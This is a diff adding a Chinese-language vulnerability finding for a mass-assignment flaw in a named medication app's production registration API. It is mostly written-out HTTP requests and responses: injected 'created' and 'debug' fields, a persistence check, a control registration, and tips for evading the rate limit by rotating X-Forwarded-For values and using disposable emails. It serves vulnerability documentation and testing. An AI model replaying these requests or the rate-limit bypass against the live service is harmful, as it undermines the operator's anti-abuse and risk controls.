@@ -1,0 +1,116 @@
+# Medisafe v3 注册 POST /api/v3/user 客户端可控字段 mass-assignment
+
+## 结论
+
+匿名注册端点 `POST /api/v3/user` 把客户端提交的 `created`（账号创建时间）与 `debug`（调试标记）
+原样反序列化进用户对象并持久化。对照观察：
+
+| 注入字段 | 服务端行为 |
+|---|---|
+| `created` | **原样落库**（实测 1000000000，GET 复核一致） |
+| `debug` | **原样落库**（实测 true） |
+| `id` | 服务端自增覆盖（31949782 ≠ 注入 31949774） |
+| `tags` | 被覆盖为服务端默认串 `ringtones\|humanapi\|iap\|chp-experiment` |
+| `role` / `accountType` / `admin` | 被剥离（响应中不存在，无提权） |
+
+默认客户端注册体固定传 `created=0`，因此通过该路径自建的账号 `created` 恒为 0——
+可作为「自建号」的指纹；反之，攻击者可把新账号伪造成任意纪元年龄并自行置 `debug=true`，
+污染依赖账号年龄 / 调试标记的反滥用、风控与 QA 判定。
+
+## 前置条件
+
+1. HTTPS 可达 `https://api.medisafeproject.com`；**零凭据**（匿名注册端点）。
+2. 请求体必须是 **gzip 压缩的 JSON**，并带 `Content-Encoding: gzip`。
+3. 必须带 `Installation-Id`（UUIDv4）与 `X-Operation-Execution-Timestamp`（epoch 毫秒）。
+4. `X-Forwarded-For` 必须是未被用尽的桶（每值约 4–5 个配额），否则 `400` + 11B `Locked User`。
+   （限速键即 XFF 字符串，换值即换桶，详见 KB `medisafe-prod-v3-user-register-xff-bucket-bypass`）
+5. 一个自控一次性邮箱用于 `account`，每发换新邮箱。
+6. 本机有 TUN / fake-IP / 全局代理时：`curl` 加 `--noproxy '*'`，`requests` 设 `trust_env=False`，
+   否则 XFF 可能被代理改写、结论失真。
+
+## 第 1 步 · 注入注册
+
+```
+POST /api/v3/user HTTP/1.1
+Host: api.medisafeproject.com
+Content-Type: application/json
+Content-Encoding: gzip
+Installation-Id: <uuid4>
+X-Operation-Execution-Timestamp: <epoch_ms>
+X-Forwarded-For: 10.94.4.20
+User-Agent: Medisafe/20880/9.52.1 (Android 13 Pixel 7) {en_US US}
+
+<gzip({
+  "fname":"Sam","lname":"Probe","account":"<新邮箱>","phone":"","password":"<强口令>",
+  "avatar":"https://example.com/a.png","birthDate":null,"os":"Android","model":"Pixel 7",
+  "version":"9.52.1","created":1000000000,"appVersion":9521,"country":"US","city":"Test",
+  "gender":1,"zipCode":"10001","watch":false,"lang":"en","themeColor":null,
+  "advertiseId":"","isDebug":false,"timeZone":"UTC","installationId":"<uuid4>",
+  "notificationStatus":false,"maestroLinkToken":"",
+  "debug":true,"id":31949774,"role":"ADMIN","accountType":"EXTERNAL",
+  "admin":true,"tags":"injected-tag-56894"
+})>
+```
+
+期望响应：
+
+```
+HTTP 200 / ~1830B
+{"user":{"id":31949782,...,"created":1000000000,...,"debug":true,
+         "tags":"ringtones|humanapi|iap|chp-experiment",...},
+ "token":{"accessToken":"eyJhbGciOiJSUzI1NiJ9..."}}
+```
+
+观察点（缺一不可）：
+- `user.id` 服务端自增（≠ 注入值）→ id 不可控；
+- `created` / `debug` 原样回显；
+- `tags` 被服务端覆盖 → 有服务端逻辑；
+- `role`/`accountType`/`admin` 不出现在响应中 → 已被剥离。
+（先记下返回的 `token.accessToken` 与 `user.id` 供下一步）
+
+## 第 2 步 · 持久化复核（关键：排除仅回显）
+
+```
+GET /api/v3/user/31949782 HTTP/1.1
+Host: api.medisafeproject.com
+Authorization: Bearer <上一步 token.accessToken>
+Installation-Id: <uuid4>
+X-Operation-Execution-Timestamp: <epoch_ms>
+```
+
+期望：`HTTP 200 / ~603B`，原文含 `"created":1000000000,"debug":true`
+→ 注入值已入库，而不是仅在建号响应里回显。
+
+## 第 3 步 · 对照（证明 created 是客户端字段而非服务端时间戳）
+
+同一端点做一次普通注册：体里 `created=0`、`isDebug=false`、**不带 `debug` 键**。
+
+```
+→ HTTP 200，uid=31949773
+→ GET /api/v3/user/31949773 → "created":0,"debug":false
+```
+
+即 `created` 并非服务端生成的时间戳，而是客户端提交值直接入库。
+
+## 判据
+
+- **成立**：200 建号后 `GET /api/v3/user/{id}` 的 `created`/`debug` 与注入值逐字节一致；
+  且普通注册对照为 `created=0, debug=false`。
+- **不成立**：GET 返回服务端当前时间戳 / `false`，或注入请求被 400 / 字段被剥离。
+
+## 失败时的常见原因
+
+| 现象 | 原因 / 处置 |
+|---|---|
+| 400 + 11B `Locked User` | 当前 XFF 桶用尽；换一个新 XFF（约 4–5 个/值） |
+| 400 且 body 带 JSON / 更长 | 缺 `Installation-Id` / `X-Operation-Execution-Timestamp`，body 未 gzip，邮箱已注册，或口令不合规则 |
+| 200 但 `created`/`debug` 为服务端默认 | 目标已引入 DTO 白名单 / `@JsonIgnoreProperties` 或字段改名，mass-assignment 面关闭 |
+| 换 XFF 仍连续 Locked | 中间层把 XFF 覆盖成真实 IP；改直连或换出口 IP |
+| 结果诡异 / 响应像拦截页 | 走了本地代理或 TUN，加 `--noproxy '*'` / `trust_env=False` |
+
+## 边界（如实）
+
+仅影响账号自身元数据：跨 uid 读写仍 `403` / 13B；不能注入 `id` 劫持既有账号；
+`role`/`accountType`/`admin` 被剥离，因此**不能借此提权**。
+价值在于伪造账号年龄与 `debug` 标记，污染基于这些字段的反滥用 / 风险 / QA 判定，
+并让后续分析者把 `debug=true` 误读为 QA 环境特征。
